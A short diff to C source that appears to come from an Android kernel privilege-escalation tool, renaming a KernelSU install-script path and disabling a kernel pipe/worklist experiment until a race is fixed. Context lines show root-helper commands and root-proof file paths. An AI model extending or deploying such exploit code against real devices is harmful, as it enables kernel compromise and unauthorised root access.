@@ -209,7 +209,7 @@ struct umh_subprocess_info
 #define ROOT_UMH_PATH "/system/bin/sh"
 #define ROOT_PROOF_PATH "/data/local/tmp/root-proof.txt"
 #define ROOT_PROOF_TMP "/data/local/tmp/.root-proof.tmp"
-#define KSU_ACTION_PATH "/data/local/tmp/ksu-install.sh"
+#define KSU_ACTION_PATH "/data/local/tmp/timer-dfroot-handoff.sh"
 #define KSU_LOADER_PATH "/data/local/tmp/ksud-s25u-kdp"
 #define ROOT_UMH_COMMAND \
     "test \"$(/system/bin/id -u)\" = 0 && umask 022" \
@@ -3629,6 +3629,14 @@ int main(int argc, char **argv)
         umhpipe_mode = 1;
         umhproof_mode = 1;
     }
+#ifndef TIMERROOT_UNSAFE_WORKLIST_EXPERIMENT
+    if (umhpipe_mode)
+    {
+        logf("[-] BZK6 kernel pipe/worklist experiment is disabled "
+             "until the worklist race is fixed\n");
+        return 78;
+    }
+#endif
     if (argc > 2 && !strcmp(argv[1], "readaddr"))
     {
         readaddr_mode = 1;
